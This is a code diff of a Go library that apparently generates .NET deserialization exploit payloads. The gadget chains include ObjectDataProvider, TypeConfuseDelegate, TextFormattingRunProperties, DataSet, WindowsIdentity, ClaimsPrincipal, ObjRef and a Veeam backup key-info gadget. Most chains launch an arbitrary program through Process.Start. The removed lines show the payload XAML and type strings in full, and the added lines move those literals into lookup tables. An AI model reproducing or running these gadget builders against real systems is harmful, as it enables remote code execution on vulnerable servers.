+	).Replace(lookupTemplate("dataset_xml_diffgram.tmpl"))
 	libraryID := 2
 	binaryLibrary := BinaryLibraryRecord{ID: libraryID, Library: systemDataAssembly}
-	className := "System.Data.DataSet"
-	memberNames := []string{"XmlSchema", "XmlDiffGram"}
+	className := lookupClass("dataset")
+	memberNames := []string{lookupMember("xml_schema"), lookupMember("xml_diff_gram")}
 	var memberValues []any
 	var additionalInfo []any
 	memberTypes := []string{
@@ -1150,7 +1124,10 @@ func CreateDataSetXMLDiffGram(payloadIn string) (string, error) {
 }
 
 func CreateTextFormattingRunProperties(program string, args string, formatter string) (string, error) {
-	xmlData := fmt.Sprintf(`<ResourceDictionary xmlns="http://schemas.microsoft.com/winfx/2006/xaml/presentation" xmlns:X="http://schemas.microsoft.com/winfx/2006/xaml" xmlns:S="clr-namespace:System;assembly=mscorlib" xmlns:D="clr-namespace:System.Diagnostics;assembly=system"><ObjectDataProvider X:Key="" ObjectType="{X:Type D:Process}" MethodName="Start"><ObjectDataProvider.MethodParameters><S:String>%s</S:String><S:String>%s</S:String></ObjectDataProvider.MethodParameters></ObjectDataProvider></ResourceDictionary>`, program, args)
+	xmlData := strings.NewReplacer(
+		"{{program}}", program,
+		"{{args}}", args,
+	).Replace(lookupTemplate("text_formatting_run_properties.xaml.tmpl"))
 
 	// validate the XML
 	if !IsValidXML([]byte(xmlData)) {
@@ -1158,10 +1135,10 @@ func CreateTextFormattingRunProperties(program string, args string, formatter st
 	}
 
 	libraryID := 2
-	className := "Microsoft.VisualStudio.Text.Formatting.TextFormattingRunProperties"
-	members := []string{"ForegroundBrush"}
+	className := lookupClass("text_formatting_run_properties")
+	members := []string{lookupMember("foreground_brush")}
 
-	binaryLibrary := BinaryLibraryRecord{ID: libraryID, Library: "Microsoft.PowerShell.Editor, Version=3.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35"}
+	binaryLibrary := BinaryLibraryRecord{ID: libraryID, Library: lookupLibrary("microsoft_powershell_editor")}
 	classInfo := ClassInfo{ObjectID: 1, Name: className, MemberCount: len(members), MemberNames: members}
 	memberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString}, members, nil) // corresponds to ForegroundBrush (a String)
 	if err != nil {
@@ -1211,7 +1188,7 @@ func CreateDataSet(program string, args string, formatter string) (string, error
 		return "", err
 	}
 	libraryID := 2
-	className := "System.Data.DataSet"
+	className := lookupClass("dataset")
 	binaryLibrary := BinaryLibraryRecord{ID: libraryID, Library: systemDataAssembly}
 
 	// MemberNames, then Types, then additional infos (for types that require it) all correspond to the memberValues
@@ -1223,16 +1200,16 @@ func CreateDataSet(program string, args string, formatter string) (string, error
 	// start creating OUTER classWithMembersAndTypes
 	// start with arrays
 	memberNames := []string{
-		"DataSet.RemotingFormat",
-		"DataSet.DataSetName",
-		"DataSet.Namespace",
-		"DataSet.Prefix",
-		"DataSet.CaseSensitive",
-		"DataSet.LocaleLCID",
-		"DataSet.EnforceConstraints",
-		"DataSet.ExtendedProperties",
-		"DataSet.Tables.Count",
-		"DataSet.Tables_0",
+		lookupMember("dataset_remoting_format"),
+		lookupMember("dataset_name"),
+		lookupMember("dataset_namespace"),
+		lookupMember("dataset_prefix"),
+		lookupMember("dataset_case_sensitive"),
+		lookupMember("dataset_locale_lcid"),
+		lookupMember("dataset_enforce_constraints"),
+		lookupMember("dataset_extended_properties"),
+		lookupMember("dataset_tables_count"),
+		lookupMember("dataset_tables_0"),
 	}
 
 	memberTypes := []string{
@@ -1350,14 +1327,14 @@ func CreateDataSet(program string, args string, formatter string) (string, error
 // ObjectDataProvider.
 func CreateObjectDataProvider(program string, args string, formatter string) (string, error) {
 	gadget := map[string]any{
-		jsonTypeField: "System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
-		"MethodName":  "Start",
-		"MethodParameters": map[string]any{
-			jsonTypeField: "System.Collections.ArrayList, mscorlib, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
-			"$values":     []any{program, args},
+		jsonTypeField:                     lookupClass("object_data_provider_assemblyqualified"),
+		lookupMember("method_name_title"): lookupMember("start"),
+		lookupMember("method_parameters"): map[string]any{
+			jsonTypeField:               lookupClass("array_list"),
+			lookupMember("json_values"): []any{program, args},
 		},
-		"ObjectInstance": map[string]any{
-			jsonTypeField: "System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+		lookupMember("object_instance"): map[string]any{
+			jsonTypeField: lookupClass("process_assemblyqualified"),
 		},
 	}
 
@@ -1381,25 +1358,25 @@ func CreateObjectDataProvider(program string, args string, formatter string) (st
 // TypeConfuseDelegate.
 func CreateTypeConfuseDelegate(program string, args string, formatter string) (string, error) {
 	mscorlibString := mscorlibAssembly
-	mscorlibSystemString := "System.String, " + mscorlibString
-	systemlibString := "System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"
-	systemlibSystemDiagString := "System.Diagnostics.Process, " + systemlibString
+	mscorlibSystemString := lookupTypeFormat("system_string_prefix") + mscorlibString
+	systemlibString := lookupLibrary("system")
+	systemlibSystemDiagString := lookupTypeFormat("process_prefix") + systemlibString
 	libraryID := 2
 
 	systemBinaryLibraryRecord := BinaryLibraryRecord{ID: libraryID, Library: systemlibString}
 
 	/////// object8
-	obj8MemberNames := []string{memberTypeField, "assembly", "target", "targetTypeAssembly", "targetTypeName", "methodName", "delegateEntry"}
+	obj8MemberNames := []string{memberTypeField, lookupMember("assembly"), lookupMember("target"), lookupMember("target_type_assembly"), lookupMember("target_type_name"), lookupMember("method_name"), lookupMember("delegate_entry")}
 	obj8MemberTypes := []string{BinaryTypeString, BinaryTypeString, BinaryTypeObject, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeSystemClass}
 	var obj8additionalInfo []any
 	obj8additionalInfo = append(obj8additionalInfo, delegateEntryClass)
 	var obj8MemberValues []any
-	obj8MemberValues = append(obj8MemberValues, BinaryObjectString{ObjectID: 11, Value: fmt.Sprintf("System.Func`3[[%s],[%s],[%s]]", mscorlibSystemString, mscorlibSystemString, systemlibSystemDiagString)})
+	obj8MemberValues = append(obj8MemberValues, BinaryObjectString{ObjectID: 11, Value: fmt.Sprintf(lookupTypeFormat("func3"), mscorlibSystemString, mscorlibSystemString, systemlibSystemDiagString)})
 	obj8MemberValues = append(obj8MemberValues, BinaryObjectString{ObjectID: 12, Value: mscorlibString})
 	obj8MemberValues = append(obj8MemberValues, ObjectNullRecord{})
 	obj8MemberValues = append(obj8MemberValues, BinaryObjectString{ObjectID: 13, Value: systemlibString})
-	obj8MemberValues = append(obj8MemberValues, BinaryObjectString{ObjectID: 14, Value: "System.Diagnostics.Process"})
-	obj8MemberValues = append(obj8MemberValues, BinaryObjectString{ObjectID: 15, Value: "Start"})
+	obj8MemberValues = append(obj8MemberValues, BinaryObjectString{ObjectID: 14, Value: lookupClass("process")})
+	obj8MemberValues = append(obj8MemberValues, BinaryObjectString{ObjectID: 15, Value: lookupMember("start")})
 	obj8MemberValues = append(obj8MemberValues, MemberReferenceRecord{IDRef: 16})
 
 	obj8ClassInfo := ClassInfo{
@@ -1420,17 +1397,17 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 	}
 
 	/////// object9
-	obj9MemberNames := []string{"Name", memberAssemblyName, memberClassName, "Signature", "Signature2", "MemberType", "GenericArguments"}
+	obj9MemberNames := []string{lookupMember("name"), memberAssemblyName, memberClassName, lookupMember("signature"), lookupMember("signature2"), lookupMember("member_type"), lookupMember("generic_arguments")}
 	obj9MemberTypes := []string{BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypeString, BinaryTypePrimitive, BinaryTypeSystemClass}
 	var obj9additionalInfo []any
 	obj9additionalInfo = append(obj9additionalInfo, PrimitiveTypeEnum["Int32"])
-	obj9additionalInfo = append(obj9additionalInfo, "System.Type[]")
+	obj9additionalInfo = append(obj9additionalInfo, lookupClass("type_array"))
 	var obj9MemberValues []any
 	obj9MemberValues = append(obj9MemberValues, MemberReferenceRecord{IDRef: 15})
 	obj9MemberValues = append(obj9MemberValues, MemberReferenceRecord{IDRef: 13})
 	obj9MemberValues = append(obj9MemberValues, MemberReferenceRecord{IDRef: 14})
-	obj9MemberValues = append(obj9MemberValues, BinaryObjectString{ObjectID: 20, Value: "System.Diagnostics.Process Start(System.String, System.String)"})
-	obj9MemberValues = append(obj9MemberValues, BinaryObjectString{ObjectID: 21, Value: "System.Diagnostics.Process Start(System.String, System.String)"})
+	obj9MemberValues = append(obj9MemberValues, BinaryObjectString{ObjectID: 20, Value: lookupClass("process_start_signature")})
+	obj9MemberValues = append(obj9MemberValues, BinaryObjectString{ObjectID: 21, Value: lookupClass("process_start_signature")})
 	obj9MemberValues = append(obj9MemberValues, 8)
 	obj9MemberValues = append(obj9MemberValues, ObjectNullRecord{})
 
@@ -1453,7 +1430,7 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 	/// obj1 class
 	var obj1AdditionalInfo []any
 	var obj1MemberValues []any
-	obj1MemberNames := []string{"Count", "Comparer", "Version", "Items"}
+	obj1MemberNames := []string{lookupMember("count"), lookupMember("comparer"), lookupMember("version_title"), lookupMember("items_list")}
 	obj1MemberTypes := []string{BinaryTypePrimitive, BinaryTypeSystemClass, BinaryTypePrimitive, BinaryTypeStringArray}
 	obj1MemberValues = append(obj1MemberValues, 2)
 	obj1MemberValues = append(obj1MemberValues, MemberReferenceRecord{IDRef: 3})
@@ -1461,7 +1438,7 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 	obj1MemberValues = append(obj1MemberValues, MemberReferenceRecord{IDRef: 4})
 
 	obj1AdditionalInfo = append(obj1AdditionalInfo, PrimitiveTypeEnum["Int32"])
-	obj1AdditionalInfo = append(obj1AdditionalInfo, fmt.Sprintf("System.Collections.Generic.ComparisonComparer`1[[%s]]", mscorlibSystemString))
+	obj1AdditionalInfo = append(obj1AdditionalInfo, fmt.Sprintf(lookupTypeFormat("comparison_comparer"), mscorlibSystemString))
 	obj1AdditionalInfo = append(obj1AdditionalInfo, PrimitiveTypeEnum["Int32"])
 
 	obj1MemberTypeInfo, err := getMemberTypeInfo(obj1MemberTypes, obj1MemberNames, obj1AdditionalInfo)
@@ -1471,7 +1448,7 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 
 	obj1ClassInfo := ClassInfo{
 		ObjectID:    1,
-		Name:        fmt.Sprintf("System.Collections.Generic.SortedSet`1[[%s]]", mscorlibSystemString),
+		Name:        fmt.Sprintf(lookupTypeFormat("sorted_set"), mscorlibSystemString),
 		MemberNames: obj1MemberNames,
 	}
 
@@ -1485,12 +1462,12 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 	/// obj3 class
 	var obj3AdditionalInfo []any
 	var obj3MemberValues []any
-	obj3MemberNames := []string{"_comparison"}
+	obj3MemberNames := []string{lookupMember("comparison")}
 	obj3MemberTypes := []string{BinaryTypeSystemClass}
 
 	obj3MemberValues = append(obj3MemberValues, MemberReferenceRecord{IDRef: 5})
 
-	obj3AdditionalInfo = append(obj3AdditionalInfo, "System.DelegateSerializationHolder")
+	obj3AdditionalInfo = append(obj3AdditionalInfo, lookupClass("delegate_serialization_holder"))
 
 	obj3MemberTypeInfo, err := getMemberTypeInfo(obj3MemberTypes, obj3MemberNames, obj3AdditionalInfo)
 	if err != nil {
@@ -1499,7 +1476,7 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 
 	obj3ClassInfo := ClassInfo{
 		ObjectID:    3,
-		Name:        fmt.Sprintf("System.Collections.Generic.ComparisonComparer`1[[%s]]", mscorlibSystemString),
+		Name:        fmt.Sprintf(lookupTypeFormat("comparison_comparer"), mscorlibSystemString),
 		MemberNames: obj3MemberNames,
 	}
 
@@ -1521,7 +1498,7 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 	/// obj5 class
 	var obj5AdditionalInfo []any
 	var obj5MemberValues []any
-	obj5MemberNames := []string{"Delegate", "method0", "method1"}
+	obj5MemberNames := []string{lookupMember("delegate"), lookupMember("method0"), lookupMember("method1")}
 	obj5MemberTypes := []string{BinaryTypeSystemClass, BinaryTypeSystemClass, BinaryTypeSystemClass}
 
 	obj5MemberValues = append(obj5MemberValues, MemberReferenceRecord{IDRef: 8})
@@ -1539,7 +1516,7 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 
 	obj5ClassInfo := ClassInfo{
 		ObjectID:    5,
-		Name:        "System.DelegateSerializationHolder",
+		Name:        lookupClass("delegate_serialization_holder"),
 		MemberNames: obj5MemberNames,
 	}
 
@@ -1551,11 +1528,11 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 
 	// classWIthID 1
 	var classWithIDOneMemberValues []any
-	classWithIDOneMemberValues = append(classWithIDOneMemberValues, BinaryObjectString{ObjectID: 22, Value: "Compare"})
+	classWithIDOneMemberValues = append(classWithIDOneMemberValues, BinaryObjectString{ObjectID: 22, Value: lookupMember("compare")})
 	classWithIDOneMemberValues = append(classWithIDOneMemberValues, MemberReferenceRecord{IDRef: 12})
-	classWithIDOneMemberValues = append(classWithIDOneMemberValues, BinaryObjectString{ObjectID: 24, Value: "System.String"})
-	classWithIDOneMemberValues = append(classWithIDOneMemberValues, BinaryObjectString{ObjectID: 25, Value: "Int32 Compare(System.String, System.String)"})
-	classWithIDOneMemberValues = append(classWithIDOneMemberValues, BinaryObjectString{ObjectID: 26, Value: "System.Int32 Compare(System.String, System.String)"})
+	classWithIDOneMemberValues = append(classWithIDOneMemberValues, BinaryObjectString{ObjectID: 24, Value: lookupClass("string")})
+	classWithIDOneMemberValues = append(classWithIDOneMemberValues, BinaryObjectString{ObjectID: 25, Value: lookupClass("int32_compare_signature_short")})
+	classWithIDOneMemberValues = append(classWithIDOneMemberValues, BinaryObjectString{ObjectID: 26, Value: lookupClass("int32_compare_signature")})
 	classWithIDOneMemberValues = append(classWithIDOneMemberValues, 8)
 	classWithIDOneMemberValues = append(classWithIDOneMemberValues, ObjectNullRecord{})
 
@@ -1566,7 +1543,7 @@ func CreateTypeConfuseDelegate(program string, args string, formatter string) (s
 	}
 	// classWIthID 2
 	var classWithIDTwoMemberValues []any
-	classWithIDTwoMemberValues = append(classWithIDTwoMemberValues, BinaryObjectString{ObjectID: 27, Value: fmt.Sprintf("System.Comparison`1[[%s]]", mscorlibSystemString)})
+	classWithIDTwoMemberValues = append(classWithIDTwoMemberValues, BinaryObjectString{ObjectID: 27, Value: fmt.Sprintf(lookupTypeFormat("comparison"), mscorlibSystemString)})
 	classWithIDTwoMemberValues = append(classWithIDTwoMemberValues, MemberReferenceRecord{IDRef: 12})
 	classWithIDTwoMemberValues = append(classWithIDTwoMemberValues, ObjectNullRecord{})
 	classWithIDTwoMemberValues = append(classWithIDTwoMemberValues, MemberReferenceRecord{IDRef: 12})
@@ -1658,7 +1635,7 @@ func CreateWindowsIdentity(program string, args string, formatter string) (strin
 	var memberValues []any
 	memberValues = append(memberValues, BinaryObjectString{ObjectID: 2, Value: innerTypeConfuseDelegateBase64})
 
-	memberNames := []string{"System.Security.ClaimsIdentity.actor"}
+	memberNames := []string{lookupMember("claims_identity_actor")}
 
 	memberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString}, memberNames, nil)
 
@@ -1668,7 +1645,7 @@ func CreateWindowsIdentity(program string, args string, formatter string) (strin
 
 	classInfo := ClassInfo{
 		ObjectID:    1,
-		Name:        "System.Security.Principal.WindowsIdentity",
+		Name:        lookupClass("windows_identity"),
 		MemberNames: memberNames,
 		MemberCount: len(memberNames),
 	}
@@ -1724,7 +1701,7 @@ func CreateClaimsPrincipal(program string, args string, formatter string) (strin
 	var memberValues []any
 	memberValues = append(memberValues, BinaryObjectString{ObjectID: 5, Value: innerTypeConfuseDelegateBase64})
 
-	memberNames := []string{"m_serializedClaimsIdentities"}
+	memberNames := []string{lookupMember("serialized_claims_identities")}
 
 	memberTypeInfo, err := getMemberTypeInfo([]string{BinaryTypeString}, memberNames, nil)
 	if err != nil {
@@ -1733,7 +1710,7 @@ func CreateClaimsPrincipal(program string, args string, formatter string) (strin
 
 	classInfo := ClassInfo{
 		ObjectID:    1,
-		Name:        "System.Security.Claims.ClaimsPrincipal",
+		Name:        lookupClass("claims_principal"),
 		MemberNames: memberNames,
 		MemberCount: len(memberNames),
 	}
@@ -1784,7 +1761,7 @@ func CreateDataSetTypeSpoof(program string, args string, formatter string) (stri
 	}
 	systemDataString := systemDataAssembly
 	binaryLibraryRecord := BinaryLibraryRecord{ID: 3, Library: systemDataString}
-	className := "System.Data.DataSet, System.Data, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"
+	className := lookupClass("dataset_spoof_class")
 
 	// create INNER class
 	var innerMemberValues []any
@@ -1821,16 +1798,16 @@ func CreateDataSetTypeSpoof(program string, args string, formatter string) (stri
 	memberValues = append(memberValues, 1)
 	memberValues = append(memberValues, MemberReferenceRecord{IDRef: 6})
 	memberNames := []string{
-		"DataSet.RemotingFormat",
-		"DataSet.DataSetName",
-		"DataSet.Namespace",
-		"DataSet.Prefix",
-		"DataSet.CaseSensitive",
-		"DataSet.LocaleLCID",
-		"DataSet.EnforceConstraints",
-		"DataSet.ExtendedProperties",
-		"DataSet.Tables.Count",
-		"DataSet.Tables_0",
+		lookupMember("dataset_remoting_format"),
+		lookupMember("dataset_name"),
+		lookupMember("dataset_namespace"),
+		lookupMember("dataset_prefix"),
+		lookupMember("dataset_case_sensitive"),
+		lookupMember("dataset_locale_lcid"),
+		lookupMember("dataset_enforce_constraints"),
+		lookupMember("dataset_extended_properties"),
+		lookupMember("dataset_tables_count"),
+		lookupMember("dataset_tables_0"),
 	}
 
 	var additionalInfo []any
@@ -1890,7 +1867,7 @@ func CreateDataSetTypeSpoof(program string, args string, formatter string) (stri
 	if err != nil {
 		return "", err
 	}
-	mscorlibBinaryLibrary := BinaryLibraryRecord{ID: 2, Library: "mscorlib"}
+	mscorlibBinaryLibrary := BinaryLibraryRecord{ID: 2, Library: lookupLibrary("mscorlib_short")}
 	mscorlibBinaryLibraryString, err := mscorlibBinaryLibrary.ToRecordBin()
 	if err != nil {
 		return "", err
@@ -1935,19 +1912,19 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, error) {
 	memberTypes := []string{BinaryTypeSystemClass, BinaryTypeObject, BinaryTypePrimitive, BinaryTypeString, BinaryTypeString, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypeStringArray}
 
 	memberNames := []string{
-		"Id",
-		"KeySetId",
-		"KeyType",
-		"Hint",
-		"DecryptedKeyValue",
-		"LocaleLCID",
-		"ModificationDateUtc",
-		"CryptoAlg",
-		"RepairRecs",
+		lookupMember("id"),
+		lookupMember("key_set_id"),
+		lookupMember("key_type"),
+		lookupMember("hint"),
+		lookupMember("decrypted_key_value"),
+		lookupMember("locale_lcid"),
+		lookupMember("modification_date_utc"),
+		lookupMember("crypto_alg"),
+		lookupMember("repair_recs"),
 	}
 
 	var additionalInfo []any
-	additionalInfo = append(additionalInfo, "System.Guid")
+	additionalInfo = append(additionalInfo, lookupClass("guid"))
 	additionalInfo = append(additionalInfo, PrimitiveTypeEnum["Int32"])
 	additionalInfo = append(additionalInfo, PrimitiveTypeEnum["Int32"])
 	additionalInfo = append(additionalInfo, PrimitiveTypeEnum["DateTime"])
@@ -1955,14 +1932,14 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, error) {
 
 	classInfo := ClassInfo{
 		ObjectID:    1,
-		Name:        "Veeam.Backup.Model.CDbCryptoKeyInfo",
+		Name:        lookupClass("veeam_crypto_key_info"),
 		MemberCount: len(memberNames),
 		MemberNames: memberNames,
 	}
 	// INNER CLASS for value
 	var innerMemberValues []any
 	var innerAdditionalInfo []any
-	innerMemberNames := []string{"_a", "_b", "_c", "_d", "_e", "_f", "_g", "_h", "_i", "_j", "_k"}
+	innerMemberNames := []string{lookupMember("guid_a"), lookupMember("guid_b"), lookupMember("guid_c"), lookupMember("guid_d"), lookupMember("guid_e"), lookupMember("guid_f"), lookupMember("guid_g"), lookupMember("guid_h"), lookupMember("guid_i"), lookupMember("guid_j"), lookupMember("guid_k")}
 	innerMemberTypes := []string{BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive, BinaryTypePrimitive}
 
 	// 08 07 07 02 02 02 02 02 02 02 02
@@ -1999,7 +1976,7 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, error) {
 	innerSystemClassWithMembersAndTypes := SystemClassWithMembersAndTypesRecord{
 		ClassInfo: ClassInfo{
 			ObjectID:    -3,
-			Name:        "System.Guid",
+			Name:        lookupClass("guid"),
 			MemberCount: len(innerMemberNames),
 			MemberNames: innerMemberNames,
 		},
@@ -2012,9 +1989,9 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, error) {
 	memberValues = append(memberValues, ObjectNullRecord{})                  // KeySetID null
 	memberValues = append(memberValues, 1)                                   // KeyType int32
 
-	memberValues = append(memberValues, BinaryObjectString{ObjectID: 4, Value: "aaaaa"}) // Hint STRING
-	memberValues = append(memberValues, BinaryObjectString{ObjectID: 5, Value: "AAAA"})  // DecryptedKeyValue STRING
-	memberValues = append(memberValues, 0x409)                                           // locallcid int // 1033
+	memberValues = append(memberValues, BinaryObjectString{ObjectID: 4, Value: lookupValue("veeam_hint")})          // Hint STRING
+	memberValues = append(memberValues, BinaryObjectString{ObjectID: 5, Value: lookupValue("veeam_decrypted_key")}) // DecryptedKeyValue STRING
+	memberValues = append(memberValues, 0x409)                                                                      // locallcid int // 1033
 
 	memberValues = append(memberValues, "\x00\x00\x00\x00\x00\x00\x00\x00") // ModificationDateUtc datetime, just needs to be 8 bytes
 	memberValues = append(memberValues, 1)                                  // CryptoAlg int 1
@@ -2048,7 +2025,7 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, error) {
 	if err != nil {
 		return "", err
 	}
-	binaryLibraryRecord := BinaryLibraryRecord{Library: "Veeam.Backup.Model, Version=12.1.0.0, Culture=neutral, PublicKeyToken=bfd684de2276783a", ID: 2}
+	binaryLibraryRecord := BinaryLibraryRecord{Library: lookupLibrary("veeam_backup_model"), ID: 2}
 	binaryLibraryRecordString, err := binaryLibraryRecord.ToRecordBin()
 	if err != nil {
 		return "", err
@@ -2081,8 +2058,8 @@ func CreateVeeamCryptoKeyInfo(url string, formatter string) (string, error) {
 func CreateObjectRef(url string, formatter string) (string, error) {
 	var firstMemberValues []any
 	var firstAdditionalInfo []any
-	firstClassName := "System.Exception"
-	firstAdditionalInfo = append(firstAdditionalInfo, "System.Runtime.Remoting.ObjRef")
+	firstClassName := lookupClass("exception")
+	firstAdditionalInfo = append(firstAdditionalInfo, lookupClass("obj_ref"))
 	firstMemberValues = append(firstMemberValues, MemberReferenceRecord{IDRef: 2})
 	firstMemberNames := []string{memberClassName}
 	firstMemberTypes := []string{BinaryTypeSystemClass}
@@ -2105,9 +2082,9 @@ func CreateObjectRef(url string, formatter string) (string, error) {
 
 	// SECOND CLASS, a value for the first one
 	var secondMemberValues []any
-	secondClassName := "System.Runtime.Remoting.ObjRef"
+	secondClassName := lookupClass("obj_ref")
 	secondMemberValues = append(secondMemberValues, BinaryObjectString{ObjectID: 3, Value: url})
-	secondMemberNames := []string{"url"}
+	secondMemberNames := []string{lookupMember("url")}
 	secondMemberTypes := []string{BinaryTypeString}
 	secondClassInfo := ClassInfo{
 		ObjectID:    2,
